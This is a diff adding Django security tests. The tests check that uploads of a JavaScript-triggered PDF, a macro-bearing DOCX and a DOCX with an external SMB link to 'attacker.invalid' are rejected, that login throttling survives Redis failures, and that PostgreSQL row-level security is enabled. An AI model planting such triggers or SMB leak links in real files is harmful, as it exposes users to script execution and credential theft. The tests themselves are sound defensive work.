@@ -19,6 +19,7 @@ from django.core.files.uploadedfile import SimpleUploadedFile
 from django.core.management import call_command
 from django.core.management.base import CommandError
 from django.test import RequestFactory, TestCase, override_settings
+from django.urls import reverse
 from django.utils import timezone
 from rest_framework import status
 from rest_framework.test import APIClient
@@ -333,3 +334,105 @@ class ProductionHardeningTests(TestCase):
         call_command('backup_database', '--instructions-only', stdout=buf)
         out_txt = buf.getvalue()
         self.assertNotIn(':pass@', out_txt)
+
+    def test_active_content_malware_payloads_rejected_on_upload(self):
+        self.client.force_authenticate(user=self.alice)
+
+        # PDF with embedded JavaScript / Launch trigger must be rejected
+        js_pdf = SimpleUploadedFile(
+            'malicious_script.pdf',
+            b'%PDF-1.4\n1 0 obj\n<< /Type /Catalog /OpenAction << /S /JavaScript /JS (app.alert(1)) >> >>\nendobj\n%%EOF',
+            content_type='application/pdf',
+        )
+        r_pdf = self.client.post(reverse('personal-document-list-create'), {'title': 'JS PDF', 'file': js_pdf}, format='multipart')
+        self.assertEqual(r_pdf.status_code, status.HTTP_400_BAD_REQUEST)
+
+        # OOXML DOCX containing VBA macro payload must be rejected
+        vba_buf = io.BytesIO()
+        with zipfile.ZipFile(vba_buf, 'w') as zf:
+            zf.writestr('[Content_Types].xml', '<Types></Types>')
+            zf.writestr('word/document.xml', '<w:document/>')
+            zf.writestr('word/vbaProject.bin', b'MZ\x90\x00macro')
+        vba_doc = SimpleUploadedFile('macro.docx', vba_buf.getvalue(), content_type='application/vnd.openxmlformats-officedocument.wordprocessingml.document')
+        r_vba = self.client.post(reverse('personal-document-list-create'), {'title': 'VBA Doc', 'file': vba_doc}, format='multipart')
+        self.assertEqual(r_vba.status_code, status.HTTP_400_BAD_REQUEST)
+
+        # OOXML DOCX with unsafe external SMB/file relationship must be rejected
+        rels_buf = io.BytesIO()
+        with zipfile.ZipFile(rels_buf, 'w') as zf:
+            zf.writestr('[Content_Types].xml', '<Types></Types>')
+            zf.writestr('word/document.xml', '<w:document/>')
+            zf.writestr('word/_rels/settings.xml.rels', '<Relationships><Relationship Id="r1" TargetMode="External" Target="smb://attacker.invalid/leak"/></Relationships>')
+        rels_doc = SimpleUploadedFile('leak.docx', rels_buf.getvalue(), content_type='application/vnd.openxmlformats-officedocument.wordprocessingml.document')
+        r_rels = self.client.post(reverse('personal-document-list-create'), {'title': 'Rels Doc', 'file': rels_doc}, format='multipart')
+        self.assertEqual(r_rels.status_code, status.HTTP_400_BAD_REQUEST)
+
+    def test_redis_outage_oom_and_eviction_cannot_disable_auth_rate_limits(self):
+        from accounts.throttles import clear_emergency_throttle_cache
+
+        clear_emergency_throttle_cache()
+        cache.clear()
+
+        # 1. Simulate Redis ConnectionError / OOM on primary cache -> fail-closed via emergency floor
+        with patch.object(cache, 'get', side_effect=ConnectionError('Redis unreachable')), \
+             patch.object(cache, 'set', side_effect=ConnectionError('OOM command not allowed')):
+            last_res = None
+            for _ in range(11):
+                last_res = self.client.post(
+                    '/api/v1/auth/login/',
+                    {'username': 'outage_probe', 'password': 'WrongPassword!123'},
+                    format='json',
+                )
+            self.assertEqual(last_res.status_code, status.HTTP_429_TOO_MANY_REQUESTS)
+            self.assertIn('Retry-After', last_res)
+            self.assertTrue(AuditLog.objects.filter(action='throttle_backend_degraded').exists())
+
+        # 2. Simulate Redis LRU eviction wiping keys mid-attack while EMERGENCY_THROTTLE_ALWAYS_ENFORCE=True
+        clear_emergency_throttle_cache()
+        cache.clear()
+        with override_settings(EMERGENCY_THROTTLE_ALWAYS_ENFORCE=True):
+            for idx in range(10):
+                cache.clear()  # simulate Redis evicting throttle_* key after every attempt
+                res = self.client.post(
+                    '/api/v1/auth/login/',
+                    {'username': f'evict_probe_{idx}', 'password': 'WrongPassword!123'},
+                    format='json',
+                )
+                self.assertNotEqual(res.status_code, status.HTTP_429_TOO_MANY_REQUESTS)
+            cache.clear()
+            blocked = self.client.post(
+                '/api/v1/auth/login/',
+                {'username': 'evict_probe_final', 'password': 'WrongPassword!123'},
+                format='json',
+            )
+            self.assertEqual(blocked.status_code, status.HTTP_429_TOO_MANY_REQUESTS)
+        clear_emergency_throttle_cache()
+
+    def test_postgresql_rls_enforced_when_running_on_postgres(self):
+        from django.db import connection
+        from config.rls import get_rls_state, rls_context
+
+        # Verify ContextVar isolation cleanly resets on exit
+        self.assertEqual(get_rls_state(), ('', '', 'anon'))
+        with rls_context(user=self.alice):
+            self.assertEqual(get_rls_state()[0], str(self.alice.id))
+            self.assertEqual(get_rls_state()[1], 'student')
+        self.assertEqual(get_rls_state(), ('', '', 'anon'))
+
+        if connection.vendor != 'postgresql':
+            return
+
+        # Verify RLS is enabled on sensitive tenant tables in PostgreSQL
+        with connection.cursor() as cursor:
+            cursor.execute(
+                "SELECT tablename, rowsecurity FROM pg_tables "
+                "WHERE schemaname = 'public' AND tablename IN ("
+                "'documents_document', 'documents_knowledgecollection', "
+                "'chat_conversation', 'chat_savedanswer', 'feedback_feedback'"
+                ") ORDER BY tablename"
+            )
+            rows = dict(cursor.fetchall())
+            self.assertTrue(rows)
+            for table_name, enabled in rows.items():
+                self.assertTrue(enabled, f"Expected PostgreSQL RLS enabled on {table_name}")
+
